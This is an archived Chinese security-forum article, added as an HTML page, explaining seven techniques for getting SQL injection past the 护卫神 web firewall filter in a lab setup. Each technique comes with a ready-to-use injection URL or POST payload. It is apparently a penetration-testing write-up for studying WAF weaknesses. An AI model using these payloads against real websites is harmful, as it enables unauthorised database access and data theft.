@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Bypass 护卫神SQL注入防御（多姿势）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Bypass 护卫神SQL注入防御（多姿势）</h1>
+
+<div class="meta">
+
+作者：Bypass
+
+<br>
+
+发布时间：2018-06-02 11:44:04
+
+<br>
+
+浏览：33973
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Bypass 护卫神SQL注入防御（多姿势）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-06-02 11:44:04</span>
+<span class="meta_comments"><a href="articles-46165.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-12068.html" title="Bypass" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Bypass</a></span>
+                        <span class="meta_eyes">33973</span>
+                        <span class="meta_thumbs_up">15</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h3>0x00 前言</h3>
+<p>​   护卫神一直专注服务器安全领域， 其中有一款产品，护卫神·入侵防护系统 ，提供了一些网站安全防护的功能，在IIS加固模块中有一个SQL防注入功能。</p>
+<p>这边主要分享一下几种思路，Bypass 护卫神SQL注入防御。</p>
+<h3>0x01 环境搭建</h3>
+<p>护卫神官网：<a href="https://www.t00ls.com/" target="_blank">http://www.huweishen.com</a></p>
+<p>软件版本：护卫神·入侵防护系统 V3.8.1 最新版本</p>
+<p>下载地址：<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fdown.huweishen.com%2Fhws.zip" target="_blank">http://down.huweishen.com/hws.zip</a></p>
+<p>测试环境：IIS+ASP/ASPX+MSSQL     IIS+PHP+MySQL</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806021141d2a8d5564e6f871c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806021141d2a8d5564e6f871c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>0x02 WAF测试</h3>
+<p>​   护卫神SQL防注入的规则几年了基本都没有什么变化，先来一张拦截测试图：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211413e805e9220e717bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211413e805e9220e717bb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势一：%00截断</h4>
+<p>%00截断是上传漏洞中常用的一个非常经典的姿势，在SQL注入中，也可以用来Bypass。</p>
+<p>在WAF层，接收参数id后，遇到%00截断，只获取到 id=1，无法获取到后面的有害参数输入；</p>
+<p>在ASPX+MSSQL中，支持%00来代替空白字符，构造的SQL语句得以成功执行，获取数据。</p>
+<p><code>http://192.168.204.132/sql.aspx?id=1%00and 1=2 union select 1,2,column_name from information_schema.columns</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211412363fe1cc42cf310.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211412363fe1cc42cf310.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>在PHP+Mysql中，可以用<code>/*%00*/</code>，同样可以进行Bypass。</p>
+<p><code>/sql.php?id=1/*%00*/union select 1,schema_name,3 from information_schema.schemata</code></p>
+<h4>姿势二：GET+POST</h4>
+<p>当同时提交GET、POST请求时，进入POST逻辑，而忽略了GET请求的有害参数输入,可轻易Bypass。</p>
+<p>在IIS+ASP/ASPX+MSSQL     IIS+PHP+MySQL 均适用。</p>
+<p><code>http://192.168.204.132/sql.aspx?id=1 and 1=2 union select 1,column_name,3 from information_schema.columns</code></p>
+<p><code>POST：aaa</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211429c9642762063ce21.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211429c9642762063ce21.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势三：unicode编码</h4>
+<p>IIS服务器支持对于unicode的解析，对关键词进行unicode编码绕过。</p>
+<p><code>http://192.168.204.132/sql.aspx?id=1 and 1=2 union s%u0045lect 1,2,column_name from information_schema.columns</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806021142aa964cdf56740c31.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806021142aa964cdf56740c31.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势四：ASPX+HPP</h4>
+<p>在ASPX中，有一个比较特殊的HPP特性，当GET/POST/COOKIE同时提交的参数id，服务端接收参数id的顺序GET,POST,COOKIE，中间通过逗号链接 。</p>
+<p>UNION、SELECT、两个关键字拆分放在GET/POST的位置，通过ASPX的这个特性连起来，姿势利用有点局限，分享一下Bypass思路。</p>
+<p><code>http://192.168.204.132/sql.aspx?id=1 and 1=2 union/*</code></p>
+<p><code>POST：id=*/select 1,column_name,3 from information_schema.columns</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211420b3a07bbb063f0ad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211420b3a07bbb063f0ad.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势五：ASP %特性</h4>
+<p>在IIS+ASP中，当我们输入un%ion，解析的时候会去掉%号，服务端接收的参数是union。</p>
+<p><code>http://192.168.204.132/sql.asp?id=1 and 1=2  un%ion select 1,2,column_name from information_schema.columns</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806021142eec2fde22c013f45.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806021142eec2fde22c013f45.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势六：缓冲区溢出</h4>
+<p>在PHP+Mysql中，使用POST 大包溢出的思路可成功Bypass。 </p>
+<p><code>http://192.168.204.132/sql.php</code></p>
+<p><code>POST:id=1 and (select 1)=(Select 0xA*49099) union select 1,schema_name,3 from information_schema.SCHEMATA</code></p>
+<p>编写一个简单的Python脚本，当A的个数填充到49099时，可成功Bypass。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211430e988c18aa029c8d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211430e988c18aa029c8d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806021143e43cffc7602d737d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806021143e43cffc7602d737d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>姿势七：黑名单绕过</h4>
+<p>护士神SQL防注入，采用的是黑名单过滤，关键字并不全，比如只过滤union select，select from却放过了，那么这里就存在很多种绕过的形式。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060211432517cc610fdb9c02.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060211432517cc610fdb9c02.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>基本上报错注入、盲注、延迟注入都可以很轻易Bypass，这时候直接利用SQLMAP，指定注入方式来获取数据。</p>
+<p>?id=1  or (select 1 from (select count(2))x from information_schema.tables group by x)a) </p>
+<p>?id=1  and 1=(updatexml(1,concat(0x3a,(select user())),1))</p>
+<p>?id=1  and extractvalue(1, concat(0x5c, (select VERSION() from information_schema.tables limit 1)))</p>
+<h3>0x03 END</h3>
+<p>​   立下的flag，开始继续更新我的WAF Bypass系列。。</p>
+<p>​   梳理了一下自己写过的WAF Bypass相关的文章，按照编写时间顺序，整理成了一个WAF Bypass实战系列，如果你准备了解WAF攻防这一块的内容，可以来了解一下。</p>
+<p><strong>第一篇：《BypassD盾IIS防火墙SQL注入防御（多姿势）》</strong></p>
+<p>​   <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxz.aliyun.com%2Ft%2F40" target="_blank">https://xz.aliyun.com/t/40</a></p>
+<p>​   2017年9月中旬写的，记录在博客园，后注册了一个马甲，发表到先知社区。</p>
+<p>​   2018年3月，又写了一篇关于新版D盾的绕过思路：《分享一个Bypass D盾_防火墙（新版）SQL注入防御的思路》 <a href="https://www.t00ls.com/thread-44628-1-1.html" target="_blank">https://www.t00ls.com/thread-44628-1-1.html</a></p>
+<p><strong>第二篇：《《Bypass X-WAF SQL注入防御（多姿势）》》</strong></p>
+<p>​   <a href="https://www.t00ls.com/thread-45302-1-1.html" target="_blank">https://www.t00ls.com/thread-45302-1-1.html</a></p>
+<p>​   2018年4月，写了一篇《X-WAF：一款适合练手的云WAF》，从代码出发，一步步理解WAF的工作原理，进行WAF Bypass。</p>
+<p><strong>第三篇：《Bypass ngx_lua_waf SQL注入防御（多姿势）》</strong></p>
+<p>​   <a href="https://www.t00ls.com/thread-45736-1-1.html" target="_blank">https://www.t00ls.com/thread-45736-1-1.html</a></p>
+<p>​   2018年5月，分享了三种另类思路 Bypass ngx_lua_waf 。</p>
+<p><strong>第四篇：《Bypass 360主机卫士SQL注入防御（多姿势）》</strong></p>
+<p>​   <a href="https://www.t00ls.com/thread-45943-1-1.html" target="_blank">https://www.t00ls.com/thread-45943-1-1.html</a></p>
+<p>​   2018年5月，分享了八种关于360主机卫士的绕过思路以及自动化Bypass的两种利用方法。</p>
+<p><strong>第五篇：《Bypass 护卫神SQL注入防御（多姿势）》</strong></p>
+<p>​   2018年6月，分享了七种姿势的绕过思路，此篇。</p>
+<p><strong>番外篇：《打破基于OpenResty的WEB安全防护（CVE-2018-9230）》</strong></p>
+<p>​   <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.anquanke.com%2Fpost%2Fid%2F103771" target="_blank">https://www.anquanke.com/post/id/103771</a></p>
+<p>自拍TCV：1</p>
+<p>​</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12068.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Bypass</span></a><span class="posts">26篇文章</span><span class="posts">415篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">一个网络安全爱好者，对技术有着偏执狂一样的追求。<br>
+<br>
+欢迎关注个人微信公众号：Bypass--</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
